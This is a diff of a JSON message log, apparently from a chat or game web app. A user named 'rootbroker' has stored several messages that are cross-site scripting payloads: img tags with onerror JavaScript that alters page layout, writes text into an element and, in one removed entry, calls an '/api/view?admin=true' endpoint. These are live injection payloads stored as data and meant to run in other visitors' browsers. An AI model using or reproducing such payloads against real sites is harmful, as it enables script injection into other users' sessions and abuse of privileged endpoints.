@@ -4,6 +4,11 @@
   "messages": [
     {
       "user": "rootbroker",
+      "text": "<img src=x onerror=\"body.style.height='100vh'\">",
+      "time": 1798200878619
+    },
+    {
+      "user": "rootbroker",
       "text": "<img src=x onerror=\"body.style.placeItems='center'\">",
       "time": 1798200871796
     },
@@ -21,11 +26,6 @@
       "user": "rootbroker",
       "text": "<img src=x onerror=\"view_txt.innerText='10929192912'\">",
       "time": 1798200744301
-    },
-    {
-      "user": "rootbroker",
-      "text": "<img src=x onerror=\"fetch('/api/view?admin=true&n=10929192912')\">",
-      "time": 1798200740022
     }
   ],
   "lastGame": {
